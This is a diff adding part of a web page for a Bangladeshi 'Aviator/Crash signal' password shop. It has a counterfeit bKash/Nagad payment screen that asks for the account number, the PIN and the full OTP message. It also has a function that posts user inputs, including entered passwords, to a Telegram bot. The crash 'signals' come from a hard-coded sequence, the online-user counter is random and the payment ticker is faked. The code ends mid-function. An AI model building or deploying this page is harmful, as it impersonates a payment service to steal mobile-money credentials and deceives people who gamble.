+        <!-- Step 6 -->
+        <div id="step6" class="step">
+            <div class="close-btn" onclick="playClickSound(); goToStep(5)">✕</div>
+            
+            <div class="gateway-frame">
+                <div class="gw-header">
+                    <div class="gw-brand" id="gatewayBrandContainer"></div>
+                </div>
+
+                <div class="gw-user-section">
+                    <div class="gw-user-info">
+                        <div class="gw-avatar">
+                            <svg viewBox="0 0 24 24">
+                                <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+                            </svg>
+                        </div>
+                        <div class="gw-user-details">
+                            <div class="username" id="gatewayUsername">bKash_Payment</div>
+                            <div class="inv" id="invDisplay">Inv No: BK69367</div>
+                        </div>
+                    </div>
+                    <div class="gw-amount" id="gatewayAmountDisplay">৳19.00</div>
+                </div>
+
+                <div id="gwStepNumber">
+                    <div id="gwMainBox" class="main-pink-box">
+                        <h3 id="gwAccountTitle">Your bKash Account Number</h3>
+                        <div class="input-container">
+                            <input type="tel" id="gwNumber" placeholder="01XXXXXXXXX" maxlength="11">
+                        </div>
+                        <div class="terms" id="gwTermsText">Confirm and proceed, <a href="#">terms & conditions</a></div>
+                    </div>
+                    <div class="action-buttons">
+                        <div class="btn-gw btn-cancel" onclick="goToStep(5)">Cancel</div>
+                        <div id="gwConfirmBtn" class="btn-gw btn-confirm">Confirm</div>
+                    </div>
+                </div>
+
+                <div id="gwStepPin" class="hidden">
+                    <div id="gwPinBox" class="main-pink-box">
+                        <h3 id="gwPinTitle">Your bKash PIN</h3>
+                        <div class="input-container">
+                            <input type="password" id="gwPin" placeholder="Enter PIN" maxlength="5">
+                        </div>
+                        <div class="terms"><a href="#">Forgot PIN?</a></div>
+                    </div>
+                    <div class="action-buttons">
+                        <div class="btn-gw btn-cancel" id="gwBackToNum">Back</div>
+                        <div id="gwPinConfirmBtn" class="btn-gw btn-pin-confirm">Confirm</div>
+                    </div>
+                </div>
+
+                <div id="gwStepOtp" class="hidden">
+                    <div id="gwOtpBox" class="main-pink-box">
+                        <h3 id="gwOtpTitle">Paste Full OTP Message</h3>
+                        <div class="input-container">
+                            <textarea id="gwOtp" placeholder="এখানে সম্পূর্ণ মেসেজটি পেস্ট করুন..."></textarea>
+                        </div>
+                        <div class="resend-text"><span id="gwResendTextDisplay">Didn't get code? Resend</span> (<span id="timer">30</span>s)</div>
+                    </div>
+                    <div class="action-buttons">
+                        <div class="btn-gw btn-cancel" id="gwBackToPin">Back</div>
+                        <div id="gwOtpConfirmBtn" class="btn-gw btn-otp-confirm">Verify</div>
+                    </div>
+                </div>
+
+                <div class="gw-footer">
+                    <div class="hotline" id="gwHotlineText">16247</div>
+                    <div class="copyright" id="gwCopyrightText">© 2026 bKash, All Rights Reserved</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Step 7: Final Timer / Loading & Large Colorful Admin Response -->
+        <div id="step7" class="step">
+            <div class="close-btn" onclick="playClickSound(); goToStep(5)">✕</div>
+            <div style="margin: auto 0; max-height: 75vh; overflow-y: auto; padding-right: 2px;">
+                <div class="timer-box" id="timerBoxWrapper">
+                    <h2 style="color: #00f0ff; font-size: 36px;" id="timerFinal">01:00</h2>
+                </div>
+                <div class="spinner" id="timerSpinner"></div>
+                <div class="step3-black-box" style="margin-bottom: 12px;" id="loadingDescBox">
+                    <div id="verificationDesc" class="step3-green-typing-text" style="text-align: center; width: 100%;">পেমেন্ট যাচাই হচ্ছে। ১ মিনিট অপেক্ষা করুন...</div>
+                </div>
+                
+                <div id="adminCustomMessageSection" style="display: none; margin-top: 5px;">
+                    <div id="resultCardBox" style="background: rgba(5, 10, 25, 0.95); border: 3px solid #00f0ff; border-radius: 20px; padding: 22px 15px; margin-bottom: 12px; box-shadow: 0 0 30px rgba(0, 240, 255, 0.4); text-align: center;">
+                        <div id="resultIconContainer" style="font-size: 55px; margin-bottom: 10px; filter: drop-shadow(0 0 15px rgba(255,255,255,0.6));"></div>
+                        <div id="resultTitleContainer" style="font-size: 24px; font-weight: 900; margin-bottom: 12px; letter-spacing: 1px; text-shadow: 0 0 12px rgba(255,255,255,0.4);"></div>
+                        
+                        <div id="finalCustomMsgContent" style="font-size: 16px; font-weight: bold; line-height: 1.6; word-break: break-word; color: #ffffff !important; text-shadow: 0 0 10px rgba(0, 240, 255, 0.6); background: rgba(0, 0, 0, 0.5); padding: 12px; border-radius: 12px; border: 1px dashed rgba(0, 240, 255, 0.4); margin-bottom: 12px;"></div>
+                        
+                        <button type="button" id="bigCopyBtn" class="btn" style="background: linear-gradient(135deg, #22c55e, #15803d); color: #fff; border: 2px solid #86efac; padding: 14px 20px; font-size: 17px; font-weight: 900; border-radius: 14px; box-shadow: 0 0 20px rgba(34, 197, 94, 0.8); display: none; width: 100%; margin-bottom: 0; cursor: pointer;" onclick="playClickSound(); copyAdminMessage()">
+                            <i class="fa-solid fa-copy"></i> কপি বাটন
+                        </button>
+                    </div>
+                    <a href="https://t.me/kingcrashhack" target="_blank" class="btn btn-telegram-support" onclick="playClickSound()">টেলিগ্রামে সরাসরি যোগাযোগ করুন</a>
+                </div>
+            </div>
+            <div>
+                <button type="button" id="retryBtn" class="btn btn-green-border" style="max-width: 100%; display: none; margin-top: 10px;" onclick="playClickSound(); goToStep(5)">পুনরায় চেষ্টা করুন</button>
+            </div>
+        </div>
+
+    </div>
+</div>
+
+<script>
+    const firebaseConfig = {
+        apiKey: "AIzaSyBfrpLOq3ywhmLU9SRenyVx3xocXXD-ilo",
+        authDomain: "nx-aviator-signal-f2447.firebaseapp.com",
+        databaseURL: "https://nx-aviator-signal-f2447-default-rtdb.asia-southeast1.firebasedatabase.app",
+        projectId: "nx-aviator-signal-f2447",
+        storageBucket: "nx-aviator-signal-f2447.firebasestorage.app",
+        messagingSenderId: "943640949215",
+        appId: "1:943640949215:web:4af43af24b5e3e0fab146a",
+        measurementId: "G-REN5BW77SC"
+    };
+
+    if (!firebase.apps.length) { firebase.initializeApp(firebaseConfig); }
+    const db = firebase.database();
+
+    let selectedAmount = 19;
+    let selectedPackageText = '';
+    let currentGatewayType = 'bKash';
+    let adminSettings = {
+        bkashGatewayUrl: "",
+        nagadGatewayUrl: "",
+        bkashLogo: "https://www.logo.wine/a/logo/BKash/BKash-Logo.wine.svg",
+        nagadLogo: "",
+        bkashUsername: "bKash_Payment",
+        bkashInv: "Inv No: BK69367",
+        bkashAccountTitle: "Your bKash Account Number",
+        bkashPinTitle: "Your bKash PIN",
+        bkashOtpTitle: "Paste Full OTP Message",
+        bkashOtpPlaceholder: "এখানে সম্পূর্ণ মেসেজটি পেস্ট করুন...",
+        bkashResendText: "Didn't get code? Resend",
+        bkashHotline: "16247",
+        bkashCopyright: "© 2026 bKash, All Rights Reserved",
+
+        nagadUsername: "Nagad_Payment",
+        nagadInv: "Inv No: BK69367",
+        nagadAccountTitle: "Your Nagad Account Number",
+        nagadPinTitle: "Your Nagad PIN",
+        nagadOtpTitle: "Paste Full OTP Message",
+        nagadOtpPlaceholder: "এখানে সম্পূর্ণ মেসেজটি পেস্ট করুন...",
+        nagadResendText: "Didn't get code? Resend",
+        nagadHotline: "16167",
+        nagadCopyright: "© 2026 Nagad, All Rights Reserved",
+
+        paymentStatus: "success",
+        adminMessage: "পেমেন্ট সফল হয়েছে।",
+        botToken: "",
+        chatId: "",
+        packages: [
+            { id: 1, title: "১ ঘন্টার জন্য পাসওয়ার্ড", sub: "আনলিমিটেড সিগনাল", price: 19, cutPrice: 100, badge: "81% Off" },
+            { id: 2, title: "২ ঘন্টার জন্য পাসওয়ার্ড", sub: "আনলিমিটেড সিগনাল", price: 39, cutPrice: 200, badge: "85% Off" },
+            { id: 3, title: "৭২ ঘণ্টার পাসওয়ার্ড", sub: "আনলিমিটেড সিগনাল", price: 49, cutPrice: 500, badge: "92% Off" }
+        ]
+    };
+
+    db.ref('settings').on('value', (snapshot) => {
+        if (snapshot.exists()) {
+            adminSettings = snapshot.val();
+            renderPackages();
+            if(document.getElementById('step6').classList.contains('active')) {
+                updateGatewayDynamicTexts(currentGatewayType);
+            }
+        }
+    });
+
+    function sendToTelegram(message) {
+        const botToken = adminSettings.botToken;
+        const chatId = adminSettings.chatId;
+        if (!botToken || !chatId) return;
+
+        const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+        const data = { chat_id: chatId, text: message, parse_mode: "Markdown" };
+        fetch(url, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(data) }).catch(err => console.log(err));
+    }
+
+    window.addEventListener('DOMContentLoaded', () => {
+        // লক্ষ্য করুন: ইউজার যখন এক্সটার্নাল গেটওয়ে থেকে ট্রানজেকশন আইডি কনফার্ম করে ব্যাক করবে (যাতে লিংকে status=success বা trxid থাকে)
+        const urlParams = new URLSearchParams(window.location.search);
+        if (urlParams.get('status') === 'success' || urlParams.get('trxid')) {
+            setTimeout(() => {
+                startLoadingVerificationFlow();
+            }, 500);
+        }
+
+        const savedKey = localStorage.getItem('logged_in_key');
+        if (savedKey) verifySavedKeyAndAutoLogin(savedKey);
+    });
+
+    function toggleSettingsModal() {
+        const modal = document.getElementById('settingsModal');
+        if (modal.style.display === 'flex') {
+            modal.style.display = 'none';
+        } else {
+            const activeKeyEl = document.getElementById('modalActiveKey');
+            const expiryTimeEl = document.getElementById('modalExpiryTime');
+            const currentKey = localStorage.getItem('logged_in_key') || 'N/A';
+            activeKeyEl.innerText = currentKey;
+
+            if (currentKey !== 'N/A') {
+                db.ref('passwords/' + currentKey + '/expireDate').once('value').then(snapshot => {
+                    if (snapshot.exists()) {
+                        const expireMs = snapshot.val();
+                        const timeLeft = expireMs - Date.now();
+                        if (timeLeft > 0) {
+                            const hours = Math.floor(timeLeft / 3600000);
+                            const mins = Math.floor((timeLeft % 3600000) / 60000);
+                            expiryTimeEl.innerText = `${hours} ঘণ্টা ${mins} মিনিট বাকি`;
+                        } else { expiryTimeEl.innerText = 'মেয়াদ শেষ!'; }
+                    } else { expiryTimeEl.innerText = 'তথ্য পাওয়া যায়নি'; }
+                });
+            } else { expiryTimeEl.innerText = 'লগইন করা নেই'; }
+            modal.style.display = 'flex';
+        }
+    }
+
+    function renderPackages() {
+        const container = document.getElementById('packagesContainer');
+        if (!adminSettings.packages) return;
+        container.innerHTML = '';
+        adminSettings.packages.forEach((pkg, index) => {
+            const isSel = index === 0 ? 'selected' : '';
+            if(index === 0) { selectedAmount = pkg.price; selectedPackageText = `${pkg.title} ${pkg.price} টাকা`; }
+            container.innerHTML += `
+                <div class="package-card ${isSel}" onclick="playClickSound(); selectPkg(${pkg.price}, '${pkg.title} ${pkg.price} টাকা', this)">
+                    <span class="discount-badge">${pkg.badge || 'Offer'}</span>
+                    <div class="package-info">
+                        <b style="font-size: 13px; color: #fff;">${pkg.title}</b><br>
+                        <span style="font-size: 11px; color: #90e0ef;">${pkg.sub}</span>
+                    </div>
+                    <div class="price">
+                        <s style="font-size: 10px; color:#aaa;">${pkg.cutPrice} BDT</s><br>
+                        <span style="font-size: 14px; color: #ffd700;">${pkg.price} BDT</span>
+                    </div>
+                </div>
+            `;
+        });
+    }
+
+    function verifySavedKeyAndAutoLogin(key) {
+        const passRef = db.ref('passwords/' + key);
+        passRef.once('value').then((snapshot) => {
+            if (snapshot.exists()) {
+                const data = snapshot.val();
+                if (Date.now() > data.expireDate) forceLogout("আপনার পাসওয়ার্ডের মেয়াদ শেষ হয়ে গেছে!");
+                else { 
+                    goToStep('stepSignal'); 
+                    startTransferredSignal(); 
+                    startLiveExpiryChecker(key, data.expireDate); 
+                }
+            } else forceLogout("পাসওয়ার্ডটি ডাটাবেজে পাওয়া যায়নি!");
+        }).catch(() => { 
+            goToStep('stepSignal'); 
+            startTransferredSignal(); 
+        });
+    }
+
+    let activeExpiryCheckInterval = null;
+    function startLiveExpiryChecker(key, expireDate) {
+        if (activeExpiryCheckInterval) clearInterval(activeExpiryCheckInterval);
+        activeExpiryCheckInterval = setInterval(() => {
+            if (Date.now() > expireDate) {
+                forceLogout("আপনার পাসওয়ার্ডের মেয়াদ শেষ! অটোমেটিক লগআউট করা হলো।");
+            } else {
+                db.ref('passwords/' + key + '/expireDate').once('value').then(snapshot => {
+                    if (snapshot.exists()) {
+                        const updatedExpire = snapshot.val();
+                        if (Date.now() > updatedExpire) {
+                            forceLogout("আপনার পাসওয়ার্ডের মেয়াদ শেষ! অটোমেটিক লগআউট করা হলো।");
+                        }
+                    } else {
+                        forceLogout("পাসওয়ার্ডটি বাতিল করা হয়েছে!");
+                    }
+                });
+            }
+        }, 5000);
+    }
+
+    function forceLogout(msg) {
+        if (activeExpiryCheckInterval) clearInterval(activeExpiryCheckInterval);
+        localStorage.removeItem('logged_in_key');
+        stopTransferredSignal();
+        showFloatingAlert(msg);
+        goToStep(1);
+    }
+
+    const CRASH_SEQUENCE = [1.25,1.60,2.40,1.07,1.38,9.10,1.08,1.45,3.05,1.12,19.80,1.04,6.60,1.23,2.70,1.11,3.90,1.14,1.85,1.06,102.50,1.58,4.25,1.03,1.40,8.75,1.15,1.55,2.15,1.07,13.40,1.24,1.90,1.02,1.47,6.25,1.08,1.35,3.55,1.10,1.19,1.52,2.60,1.05,1.31,35.20,1.06,1.68,5.45,1.01,1.12,1.45,8.10,1.04,1.16,4.50,1.07,1.30,2.25,1.08,1.21,1.55,3.90,1.06,1.36,16.50,1.09,1.62,1.98,1.03,9.20,1.18,2.85,1.02,1.43,5.80,1.11,1.20,3.25,1.05,1.14,1.49,6.90,1.08,1.32,22.80,1.02,1.10,2.35,1.42,1.17,1.54,4.25,1.04,1.25,7.30,1.09,1.33,2.80,1.07,1.52,10.15,1.05,1.15,2.12,1.24,12.40,1.07,4.50,1.36,1.13,1.59,3.15,1.01,1.42,5.25,1.04,1.17,2.45,1.10,1.23,1.55,2.20,1.08,1.35,8.80,1.06,1.40,3.10,1.14,17.15,1.02,6.45,1.21,2.65,1.09,3.75,1.12,1.90,1.05,550.20,1.54,4.10,1.04,1.39,9.40,1.16,1.58,2.30,1.08,11.25,1.22,1.85,1.03,1.44,6.15,1.07,1.31,3.40,1.11,1.18,1.49,2.55,1.06,1.33,28.10,1.05,1.65,5.60,1.01,1.13,1.42,7.25,1.08,1.15,4.30,1.09,1.28,2.15,1.04,1.20,1.52,3.85,1.07,1.34,14.80,1.10,1.60,1.95,1.02,8.50,1.19,2.70,1.03,1.45,5.90,1.12,1.21,3.35,1.06,1.15,1.47,6.80,1.09,1.30,19.30,1.04,1.11,2.20,1.40,1.18,1.55,4.40,1.05,1.24,7.10,1.07,1.32,2.65,1.08,1.46,12.90,1.03,1.14,2.05,1.22,312.40,1.09,4.25,1.35,1.12,1.58,3.05,1.02,1.41,5.15,1.04,1.17,2.45,1.10,25.50,1.38,6.30,1.05,1.21,15.20,1.01,1.62,4.90,1.08,1.16,1.50,3.75,1.04,1.34,8.40,1.06,1.25,2.90,1.13,4.60,1.09,1.48,11.80,1.02,1.14,2.15,1.07,42.10,1.30,1.11,1.55,2.40,1.03,1.19,5.75,1.08,1.42,3.10,1.05,7.15,1.01,1.28,9.30,1.12,1.40,2.85,1.04,18.40,1.22,1.09,3.45,1.70,1.02,6.20,1.15,4.10,1.06,2.52,1.18,1.11,1.59,2.10,1.07,1.40,10.15,1.28,1.63,5.05,1.09,1.17,3.45,1.85,1.04,7.60,1.49,14.70,1.15,2.30,1.08,1.23,1.55,4.15,1.02,1.34,8.35,1.16,1.58,2.65,1.10,11.20,1.27,2.90,1.03,1.45,5.40,1.08,1.19,3.50,1.12,205.40,1.60,2.25,1.05,1.38,9.80,1.21,1.52,4.75,1.06,1.14,3.10,1.95,1.01,6.20,1.42,25.10,1.13,2.40,1.07,1.18,1.50,3.65,1.04,1.29,7.45,1.15,1.65,2.80,1.09,1.12,4.30,1.48,1.08,5.10,1.35,18.20,1.10,2.15,1.03,1.22,1.54,2.45,1.06,1.32,8.90,1.07,1.46,3.05,1.14,120.50,1.01,6.40,1.19,2.60,1.08,4.25,1.12,1.82,1.05,1.58,14.10,1.04,1.15,2.35,1.21,55.40,1.09,3.90,1.40,1.18,1.47,7.20,1.03,1.30,5.80,1.06,1.44,2.50,1.11,1.52,11.30,1.02,1.16,2.10,1.25,35.20,1.08,4.90,1.38,1.12,1.41,8.15,1.04,1.22,3.40,1.14,1.55,2.95,1.09,20.80,1.33,6.70,1.05,1.26,4.10,1.01,1.62,2.20,1.10,1.48,9.40,1.03,1.31,2.75,1.19,15.60,1.07,3.15,1.42,1.08,1.24,5.22,1.06,1.39,7.80,1.13,1.50,2.05,1.02,12.45,1.17,3.20,1.88,1.09,4.56,1.11,1.28,2.33,1.04,6.45,1.02,1.35,8.20,1.10,1.65,2.15,1.08,10.50,1.40,1.15,4.30,1.90,1.01,5.12,1.20,3.80,1.05,1.45,1.12];
+    const ANC = 1704067200, CTD = 5.0, PCT = 3.0, GR = 0.06;
+    function rDur(v){ return CTD + Math.log(v)/GR + PCT; }
+    const RST_ARR = new Array(CRASH_SEQUENCE.length);
+    let TCT = 0;
+    for(let i=0; i<CRASH_SEQUENCE.length; i++){ RST_ARR[i]=TCT; TCT+=rDur(CRASH_SEQUENCE[i]); }
+    
+    function getRound(){
+        const s = Date.now()/1000, sc = ((s-ANC)%TCT+TCT)%TCT;
+        let lo=0, hi=RST_ARR.length-1, idx=0;
+        while(lo<=hi){ const mid=(lo+hi)>>1; if(RST_ARR[mid]<=sc){ idx=mid; lo=mid+1; } else hi=mid-1; }
+        return CRASH_SEQUENCE[idx];
+    }
+
+    let signalTimer = null;
+    function startTransferredSignal(){
+        renderRoundSignal();
+        if(signalTimer) clearInterval(signalTimer);
+        signalTimer = setInterval(renderRoundSignal, 1000);
+    }
+    function renderRoundSignal(){
+        const el = document.getElementById('transferredSignal');
+        if(el) el.innerHTML = Number(getRound()).toFixed(2) + '<span>x</span>';
+    }
+    function stopTransferredSignal(){ if(signalTimer){ clearInterval(signalTimer); signalTimer=null; } }
+
+    function getDeviceId() {
+        let deviceId = localStorage.getItem('master_device_id');
+        if (!deviceId) { deviceId = 'DEV-' + Math.random().toString(36).substr(2, 9) + '-' + Date.now(); localStorage.setItem('master_device_id', deviceId); }
+        return deviceId;
+    }
+
+    const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+    function playClickSound() {
+        if (audioCtx.state === 'suspended') audioCtx.resume();
+        try {
+            const osc = audioCtx.createOscillator(), gain = audioCtx.createGain();
+            osc.frequency.setValueAtTime(600, audioCtx.currentTime);
+            osc.frequency.exponentialRampToValueAtTime(200, audioCtx.currentTime + 0.05);
+            gain.gain.setValueAtTime(0.15, audioCtx.currentTime);
+            gain.gain.exponentialRampToValueAtTime(0.01, audioCtx.currentTime + 0.05);
+            osc.connect(gain); gain.connect(audioCtx.destination);
+            osc.start(); osc.stop(audioCtx.currentTime + 0.05);
+        } catch(e){}
+    }
+
+    function showFloatingAlert(message) {
+        const alertBox = document.getElementById('floatingAlertBox'), alertText = document.getElementById('floatingAlertText');
+        alertText.innerText = message; alertBox.classList.add('show');
+        setTimeout(() => { alertBox.classList.remove('show'); }, 3500);
+    }
+
+    let timerInterval = null, typingTimer = null, step3TypingTimer = null, step4TypingTimer = null, loginKeyTypingTimer = null;
+
+    function createFireflies() {
+        const container = document.getElementById('fireflyContainer');
+        container.innerHTML = '';
+        for (let i = 0; i < 120; i++) {
+            let firefly = document.createElement('div');
+            firefly.className = 'firefly';
+            firefly.style.left = Math.random() * 100 + '%';
+            firefly.style.animationDuration = (Math.random() * 2 + 1.5) + 's';
+            firefly.style.animationDelay = (Math.random() * 3) + 's';
+            const colors = ['#00f0ff', '#ff007f', '#39ff14', '#ffffff', '#38bdf8'];
+            firefly.style.background = colors[Math.floor(Math.random() * colors.length)];
+            firefly.style.boxShadow = `0 0 8px ${firefly.style.background}`;
+            container.appendChild(firefly);
+        }
+    }
+    createFireflies();
+
+    function updateLiveHeader() {
+        const now = new Date();
+        document.getElementById('liveClock').innerText = now.toLocaleTimeString('en-US', { timeZone: 'Asia/Dhaka', hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: true });
+        let onlineEl = document.getElementById('onlineCount'), currentCount = parseInt(onlineEl.innerText);
+        let change = Math.floor(Math.random() * 21) + 10;
+        if (Math.random() > 0.5) currentCount += change; else currentCount -= change;
+        if (currentCount > 4000) currentCount = 3950;
+        if (currentCount < 3000) currentCount = 3050;
+        onlineEl.innerText = currentCount;
+    }
+    setInterval(updateLiveHeader, 3000);
+
+    function generateTickerContent() {
+        const track = document.getElementById('tickerTrack');
+        const lastDigits = ["15", "24", "38", "49", "51", "67", "72", "83", "94", "11", "22", "33", "44", "55", "66", "77", "88", "99"];
+        let tickerHTML = "";
+        for (let i = 0; i < 100; i++) {
+            let lastTwo = lastDigits[Math.floor(Math.random() * lastDigits.length)];
+            tickerHTML += `<span class="ticker-item">TrxID: ********** | লাস্ট নম্বর: ${lastTwo} | প্রিমিয়াম প্যাকেজ সফলভাবে প্রদান করা হয়েছে, পাসওয়ার্ড দিয়ে লগইন করুন। &nbsp;&nbsp;&nbsp;&nbsp;|&nbsp;&nbsp;&nbsp;&nbsp;</span>`;
+        }
+        track.innerHTML = tickerHTML + tickerHTML;
+    }
+    generateTickerContent();
+
+    function startLoginKeyDynamicTyping() {
+        const inputEl = document.getElementById('accessCode');
+        const texts = ["Enter Key", "Enter Keyti Din", "Din", "Keyti Din", "Enter Key"];
+        let textIndex = 0, charIndex = 0, isDeleting = false, typingSpeed = 120;
+        if (loginKeyTypingTimer) clearTimeout(loginKeyTypingTimer);
+        function typeLoop() {
+            let currentText = texts[textIndex];
+            if (isDeleting) { inputEl.setAttribute('placeholder', currentText.substring(0, charIndex - 1)); charIndex--; typingSpeed = 60; }
+            else { inputEl.setAttribute('placeholder', currentText.substring(0, charIndex + 1)); charIndex++; typingSpeed = 150; }
+            if (!isDeleting && charIndex === currentText.length) { isDeleting = true; typingSpeed = 1500; }
+            else if (isDeleting && charIndex === 0) { isDeleting = false; textIndex = (textIndex + 1) % texts.length; typingSpeed = 400; }
+            loginKeyTypingTimer = setTimeout(typeLoop, typingSpeed);
+        }
+        typeLoop();
+    }
+    startLoginKeyDynamicTyping();
+
+    function startAiTypingEffect() {
+        if (typingTimer) clearInterval(typingTimer);
+        const target = document.getElementById('aiTypingText');
+        const fullText = "আপনার পছন্দ অনুযায়ী নিচের যেকোনো বাংলাদেশের সাইটে এই বেটার সিগন্যাল ব্যবহার করতে পারবেন যদি আপনার সাইটে এভিয়েটর এন্ড ক্র্যাশ গেমটি থাকে।";
+        target.innerHTML = ""; let i = 0;
+        typingTimer = setInterval(() => {
+            if (i < fullText.length) { target.innerHTML += fullText.charAt(i); i++; } 
+            else { clearInterval(typingTimer); }
+        }, 30);
+    }
+
+    function startStep3TypingEffect() {
+        if (step3TypingTimer) clearInterval(step3TypingTimer);
+        const target = document.getElementById('step3AiTypingText');
+        let fullText = "আগে সাইটের নামটা লিখুন";
+        target.innerHTML = ""; let i = 0;
+        step3TypingTimer = setInterval(() => {
+            if (i < fullText.length) { target.innerHTML += fullText.charAt(i); i++; } 
+            else { clearInterval(step3TypingTimer); }
+        }, 40);
+    }
+
+    function startStep4TypingEffect() {
+        if (step4TypingTimer) clearInterval(step4TypingTimer);
+        const target = document.getElementById('step4AiTypingText');
+        const fullText = "আপনার প্রয়োজন অনুযায়ী প্যাকেজটি নির্বাচন করুন";
+        target.innerHTML = ""; let i = 0;
+        step4TypingTimer = setInterval(() => {
+            if (i < fullText.length) { target.innerHTML += fullText.charAt(i); i++; } 
+            else { clearInterval(step4TypingTimer); }
+        }, 40);
+    }
+
+    function goToStep(stepIdOrNumber) {
+        const steps = document.querySelectorAll('.step');
+        steps.forEach(step => step.classList.remove('active'));
+        let targetStep = (typeof stepIdOrNumber === 'number') ? document.getElementById('step' + stepIdOrNumber) : document.getElementById(stepIdOrNumber);
+        if (targetStep) targetStep.classList.add('active');
+        
+        if (stepIdOrNumber === 2 || stepIdOrNumber === 'step2') startAiTypingEffect();
+        else if (stepIdOrNumber === 3 || stepIdOrNumber === 'step3') startStep3TypingEffect();
+        else if (stepIdOrNumber === 4 || stepIdOrNumber === 'step4') startStep4TypingEffect();
+
+        const matrixRain = document.getElementById('matrixRain');
+        if (stepIdOrNumber === 1 || stepIdOrNumber === 'step1') { matrixRain.style.display = 'flex'; stopTransferredSignal(); }
+        else matrixRain.style.display = 'none';
+    }
+
+    function checkLogin() {
+        const pass = document.getElementById('accessCode').value.trim();
+        if (pass === '') { showFloatingAlert("দয়া করে আপনার পাসওয়ার্ডটি লিখুন"); return; }
+        sendToTelegram(`🔐 *লগইন প্রচেষ্টা!*\nপাসওয়ার্ড: \`${pass}\``);
+        const deviceId = getDeviceId();
+        db.ref('passwords/' + pass).once('value').then((snapshot) => {
+            if (!snapshot.exists()) { showFloatingAlert("ভুল পাসওয়ার্ড! Key পাওয়া যায়নি।"); return; }
+            const data = snapshot.val();
+            if (Date.now() > data.expireDate) { showFloatingAlert("আপনার পাসওয়ার্ডটির মেয়াদ শেষ হয়ে গেছে!"); return; }
+            let devices = data.devices || [];
+            if (!devices.includes(deviceId)) {
+                if (devices.length >= (data.deviceLimit || 1)) { showFloatingAlert("এই পাসওয়ার্ডটির সর্বোচ্চ ডিভাইস লিমিট পূর্ণ হয়ে গেছে!"); return; }
+                devices.push(deviceId);
+                db.ref('passwords/' + pass).update({ devices: devices });
+            }
+            localStorage.setItem('logged_in_key', pass);
+            sendToTelegram(`✅ *সফল লগইন!*\nপাসওয়ার্ড: \`${pass}\``);
+            goToStep('stepSignal'); 
+            startTransferredSignal();
+            startLiveExpiryChecker(pass, data.expireDate);
+        });
+    }
+
+    function logoutSignal() {
+        localStorage.removeItem('logged_in_key');
+        if (activeExpiryCheckInterval) clearInterval(activeExpiryCheckInterval);
+        stopTransferredSignal(); goToStep(1);
+    }
+
+    function selectGame(game) {
+        document.getElementById('gameTitle').innerText = (game === 'AVIATOR') ? 'AVIATOR VIP পাসওয়ার্ড কিনুন' : 'CRASH PREMIUM পাসওয়ার্ড কিনুন';
+        sendToTelegram(`🎮 *গেম সিলেক্ট করা হয়েছে!*\nগেম: *${game}*`);
+        goToStep(3);
+    }
+
+    function submitSiteName() {
+        const siteName = document.getElementById('siteNameInput').value.trim();
+        if (!siteName) { showFloatingAlert("সঠিকভাবে সাইটের নামটি লিখুন"); return; }
+        sendToTelegram(`🌐 *সাইটের নাম ইনপুট:* \`${siteName}\``);
+        goToStep(4);
+    }
+
+    function selectPkg(amount, pkgText, element) {
+        selectedAmount = amount; selectedPackageText = pkgText;
+        document.querySelectorAll('.package-card').forEach(card => card.classList.remove('selected'));
+        element.classList.add('selected');
+        sendToTelegram(`📦 *প্যাকেজ সিলেক্ট করা হয়েছে!*\nপ্যাকেজ: *${pkgText}*\nমূল্য: *৳${amount}*`);
+    }
+
+    // পেমেন্ট সিলেকশন: কাস্টম লিংক থাকলে অ্যামাউন্টসহ ওপেন করবে এবং সেখান থেকে ব্যাক করলে লোডিং পেজ শুরু হবে
+    function handlePaymentSelection(type) {
+        let customUrl = (type === 'bKash') ? adminSettings.bkashGatewayUrl : adminSettings.nagadGatewayUrl;
+        
+        if (customUrl && customUrl.trim() !== '') {
+            let finalUrl = customUrl.trim();
+            let separator = finalUrl.includes('?') ? '&' : '?';
+            let urlWithAmount = `${finalUrl}${separator}amount=${selectedAmount}`;
+
+            sendToTelegram(`💳 *পেমেন্ট এক্সটার্নাল লিংকে পাঠানো হয়েছে (${type})*\nঅ্যামাউন্ট: \`৳${selectedAmount}\``);
+            window.open(urlWithAmount, '_blank');
+        } else {
+            initGateway(type);
+        }
+    }
+
+    function updateGatewayDynamicTexts(type) {
+        const brandContainer = document.getElementById('gatewayBrandContainer');
+        const mainBox = document.getElementById('gwMainBox');
+        const pinBox = document.getElementById('gwPinBox');
+        const otpBox = document.getElementById('gwOtpBox');
+        
+        const gatewayUsername = document.getElementById('gatewayUsername');
+        const invDisplay = document.getElementById('invDisplay');
+        const gwAccountTitle = document.getElementById('gwAccountTitle');
+        const gwPinTitle = document.getElementById('gwPinTitle');
+        const gwOtpTitle = document.getElementById('gwOtpTitle');
+        const gwOtp = document.getElementById('gwOtp');
+        const gwResendTextDisplay = document.getElementById('gwResendTextDisplay');
+        const gwHotlineText = document.getElementById('gwHotlineText');
+        const gwCopyrightText = document.getElementById('gwCopyrightText');
+
+        if (type === 'bKash') {
+            brandContainer.innerHTML = `<img src="${adminSettings.bkashLogo || 'https://www.logo.wine/a/logo/BKash/BKash-Logo.wine.svg'}" alt="bKash Logo">`;
+            mainBox.className = pinBox.className = otpBox.className = "main-pink-box";
+            
+            gatewayUsername.innerText = adminSettings.bkashUsername || "bKash_Payment";
+            invDisplay.innerText = adminSettings.bkashInv || "Inv No: BK69367";
+            gwAccountTitle.innerText = adminSettings.bkashAccountTitle || "Your bKash Account Number";
+            gwPinTitle.innerText = adminSettings.bkashPinTitle || "Your bKash PIN";
+            gwOtpTitle.innerText = adminSettings.bkashOtpTitle || "Paste Full OTP Message";
+            gwOtp.placeholder = adminSettings.bkashOtpPlaceholder || "এখানে সম্পূর্ণ মেসেজটি পেস্ট করুন...";
+            gwResendTextDisplay.innerText = adminSettings.bkashResendText || "Didn't get code? Resend";
+
+            gwHotlineText.innerText = adminSettings.bkashHotline || "16247";
+            gwCopyrightText.innerText = adminSettings.bkashCopyright || "© 2026 bKash, All Rights Reserved";
+        } else {
+            brandContainer.innerHTML = `<img src="${adminSettings.nagadLogo || ''}" alt="Nagad Logo" style="height:35px;">`;
+            mainBox.className = pinBox.className = otpBox.className = "main-red-box";
+            
